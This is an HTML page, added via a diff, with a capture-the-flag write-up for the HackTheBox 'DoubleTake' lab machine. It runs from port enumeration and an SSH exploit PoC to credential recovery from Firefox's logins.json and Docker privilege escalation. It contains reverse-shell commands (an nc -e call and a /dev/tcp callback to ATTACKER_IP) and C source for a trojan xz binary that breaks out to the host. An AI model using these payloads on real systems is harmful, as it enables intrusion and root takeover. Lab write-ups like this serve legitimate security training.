@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<meta name="theme-color" content="#030305"/>
+<title>DoubleTake - HTB Write Up | pumkin</title>
+<meta name="description" content="HackTheBox DoubleTake (Easy, Linux) write up: SSHole, Firefox credential recovery, and Docker archive upload privilege escalation."/>
+<link rel="icon" href="../cat.png"/>
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+:root{--bg:#030305;--border:rgba(255,255,255,.06);--text:#fafafa;--muted:#9ca3af;--dim:#6b7280;--purple:#c084fc;--emerald:#34d399}
+body{background:var(--bg);color:var(--text);font-family:'Inter',system-ui,-apple-system,sans-serif;min-height:100vh;overflow-x:hidden;position:relative}body::before{content:'';position:fixed;inset:0;background:linear-gradient(rgba(255,255,255,.015) 1px,transparent 1px),linear-gradient(90deg,rgba(255,255,255,.015) 1px,transparent 1px);background-size:60px 60px;z-index:0;pointer-events:none}.cyber-grid{position:fixed;inset:0;z-index:0;pointer-events:none;overflow:hidden}.cyber-grid::before{content:'';position:absolute;width:100%;height:100%;background:radial-gradient(circle at 50% 0%,rgba(168,85,247,.08),transparent 50%)}
+main{position:relative;z-index:1;min-height:100vh;width:100%;padding:2rem .75rem}@media(min-width:768px){main{padding:3rem 1rem}}.max-w{max-width:72rem;width:100%;margin:0 auto}.nav-row{display:flex;align-items:center;gap:1rem;margin-bottom:2rem;flex-wrap:wrap}.back-btn{display:inline-flex;align-items:center;gap:.5rem;padding:.5rem 1rem;border-radius:.75rem;background:rgba(255,255,255,.03);border:1px solid var(--border);color:var(--muted);text-decoration:none;font-family:monospace;font-size:.75rem;text-transform:uppercase;letter-spacing:.1em}.back-btn:hover{color:#c084fc;border-color:rgba(168,85,247,.5)}.icon-sm{width:14px;height:14px}.panel{background:#0a0b0f;border:1px solid var(--border);border-radius:1rem;overflow:hidden}.writeup-body{padding:1.25rem;max-width:none;margin:0 auto}@media(min-width:768px){.writeup-body{padding:2rem}}.meta{color:var(--dim);font-size:.75rem;font-family:monospace;letter-spacing:.1em;text-transform:uppercase;margin-bottom:1rem}h1{font-size:1.75rem;font-weight:800;text-transform:uppercase;margin-bottom:1.5rem}@media(min-width:768px){h1{font-size:2.5rem}}h2{font-size:1.25rem;color:var(--purple);margin:2.5rem 0 1rem;padding-bottom:.5rem;border-bottom:1px solid var(--border)}p,li{color:var(--muted);font-size:.95rem;line-height:1.75}p{margin-bottom:1rem}ul,ol{margin:0 0 1rem 1.25rem}li{margin-bottom:.25rem}strong{color:var(--text)}a{color:var(--purple)}code{font-family:monospace;font-size:.85rem;background:rgba(168,85,247,.1);color:var(--purple);padding:2px 6px;border-radius:6px}pre{background:rgba(0,0,0,.5);border:1px solid var(--border);border-radius:.75rem;padding:1rem;margin:1rem 0;font:.8rem/1.6 monospace;color:var(--emerald);white-space:pre-wrap;overflow-wrap:anywhere}.info-grid{display:grid;grid-template-columns:1fr;gap:.75rem;margin:1rem 0}@media(min-width:768px){.info-grid{grid-template-columns:repeat(3,1fr)}}.info-cell{background:rgba(0,0,0,.3);border:1px solid var(--border);border-radius:.75rem;padding:1rem}.lbl{color:var(--dim);font:.65rem monospace;text-transform:uppercase;letter-spacing:.1em;margin-bottom:.25rem}.val{font-size:.9rem;font-weight:600}.tag{display:inline-block;padding:2px 10px;border-radius:9999px;font:.7rem monospace;letter-spacing:.1em;text-transform:uppercase}.tag-easy{background:rgba(52,211,153,.1);border:1px solid rgba(52,211,153,.3);color:var(--emerald)}.tag-linux{background:rgba(168,85,247,.1);border:1px solid rgba(168,85,247,.3);color:var(--purple)}.footer{text-align:center;padding-top:3rem;color:var(--dim);font:10px monospace;letter-spacing:.15em;text-transform:uppercase}
+</style>
+</head>
+<body><div class="cyber-grid"></div><main><div class="max-w">
+<div class="nav-row"><a href="../writeups.html" class="back-btn"><svg class="icon-sm" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2"><path d="m12 19-7-7 7-7"/><path d="M19 12H5"/></svg>Write Ups</a><a href="../challenges.html" class="back-btn">Challenges</a><a href="../index.html" class="back-btn">Home</a></div>
+<div class="panel"><div class="writeup-body"><p class="meta">hackthebox / easy / linux</p><h1>DoubleTake</h1>
+<div class="info-grid"><div class="info-cell"><div class="lbl">Platform</div><div class="val">HackTheBox</div></div><div class="info-cell"><div class="lbl">Difficulty</div><div class="val"><span class="tag tag-easy">Easy</span></div></div><div class="info-cell"><div class="lbl">OS</div><div class="val"><span class="tag tag-linux">Linux</span></div></div></div>
+
+<h2>Enumeration</h2><pre>Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 10.6 (protocol 2.0)
+80/tcp open  http    nginx 1.24.0 (Ubuntu)
+| http-auth:
+| HTTP/1.1 401 UNAUTHORIZED
+|_  Basic realm=Zentara
+|_http-server-header: nginx/1.24.0 (Ubuntu)
+|_http-title: Site doesn't have a title (text/html; charset=utf-8).
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel</pre><p>The site is asking for a login, but none is provided.</p><p>We can see that port 22 is open using OpenSSH 10.6, which is vulnerable to <a href="https://github.com/gabrielunknown/CVE-2026-123158_SSHole/">CVE-2026-123158</a>, called SSHole.</p><p>We will use the POC provided at <a href="https://github.com/gabrielunknown/CVE-2026-123158_SSHole/">https://github.com/gabrielunknown/CVE-2026-123158_SSHole/</a>.</p>
+
+<h2>Foothold</h2><p>Using the exploit shows that the user <code>alpine</code> is vulnerable to the attack:</p><pre>CVE-2026-123158 -- SSHole
+OpenSSH Password Bypass | musl libc | Alpine Linux
+CVSS 3.1: 8.1 (High)   Disclosure: 2026-11-05
+
+[*] Target  : alpine@10.129.158.81:22
+[*] Password: 300 bytes ('AAAAAAAA...AAAA')</pre><pre>python exploit.py --single 10.129.158.81 --user alpine --cmd 'nc 10.10.16.70 1337 -e sh'</pre><p><code>nc</code> is present on the machine, gaining access to a shell. We are using <code>sh</code> because bash is not on the machine.</p>
+
+<h2>Credential Recovery</h2><pre>pwd
+/home/alpine
+ls
+ls -la
+total 16
+drwxr-sr-x    1 alpine   alpine        4096 Nov 10 20:15 .
+drwxr-xr-x    1 root     root          4096 Nov 10 20:15 ..
+drwxr-xr-x    3 alpine   alpine        4096 Nov 10 20:15 .mozilla</pre><p>There is only a hidden folder in the user directory. In this folder there is a user profile containing the login information.</p><pre>cat logins.json
+{"nextId":2,"logins":[{"id":1,"hostname":"http://172.17.0.1","httpRealm":"Zentara","formActionOrigin":null,"usernameField":"","passwordField":"","encryptedUsername":"Ym9i","encryptedPassword":"Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ==","guid":"{a1b2c3d4-e5f6-7890-abcd-ef1234567890}","encType":0,"timeCreated":1730000000000,"timeLastUsed":1730900000000,"timePasswordChanged":1730000000000,"timesUsed":14}],"potentiallyVulnerablePasswords":[],"dismissedBreachAlertsByLoginGUID":{},"version":3}</pre><pre>"encryptedUsername":"Ym9i","encryptedPassword":"Q29ycmVjdEhvcnNlQmF0dGVyeVN0YXBsZQ=="</pre><p>This looks like base64 encoding, decoding it gives:</p><pre>username: bob
+password: CorrectHorseBatteryStaple</pre><p>We can use those credentials to login using ssh, getting the user flag.</p>
+
+<h2>Privilege Escalation</h2><p>Using the found credentials, we can login to the HTTP site from the start. Here is running <code>Zentara v2.4.1</code>.</p><p>The status page reveals the docker version <code>29.5.0</code>. <code>CVE-2026-41567</code>: Docker Archive Upload Vulnerability, xz and unpigz are affected.</p><p>We have to build a trojan replacement for <code>xz</code> and upload it to the attacker machine. When the docker daemon invokes it, the process inherits <code>CAP_SYS_ADMIN</code> and runs in the host PID namespace.</p>
+
+<h2>Trojan xz Binary</h2><p>Here is a C script to create the binary:</p><pre>#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+#include &lt;sys/mount.h&gt;
+
+int main(int argc, char *argv[]) {
+    mount("proc", "/proc", "proc", 0, NULL);
+    chroot("/proc/1/root");
+    chdir("/");
+    execl("/bin/bash", "bash", "-c",
+        "bash -i &gt;&amp; /dev/tcp/{ATTACKER_IP}/4444 0&gt;&amp;1", NULL);
+    return 1;
+}</pre><pre>gcc -static -o xz xz.c</pre><p>We need to package the trojan in the same path that Docker will resolve it, meaning <code>/usr/bin</code>:</p><pre>mkdir -p /usr/bin
+cp xz /usr/bin/xz
+tar cf plant.tar /usr/bin/xz</pre>
+
+<h2>Triggering the Archive Upload</h2><p>Uploads are blocked on the website, we need to use the endpoint</p><pre>curl -u bob:CorrectHorseBatteryStaple \
+-F 'archive=@plant.tar' \
+-F 'workspace=/' \
+http://doubletake.htb/deploy</pre><p>After that, we need to upload a minimal xz-compressed archive to trigger it</p><pre>echo a &gt; b &amp;&amp; tar cf - b | xz &gt; trigger.tar.xz</pre><p>Start a listener on your machine and trigger it using the upload</p><pre>curl -u bob:CorrectHorseBatteryStaple \
+-F 'archive=@trigger.tar.xz' \
+-F 'workspace=/workspace' \
+http://10.129.234.54/deploy</pre><p>You should receive a connection to your listener as root. Get the root flag.</p>
+</div></div><p class="footer">pumkin / write ups</p>
+</div></main></body></html>
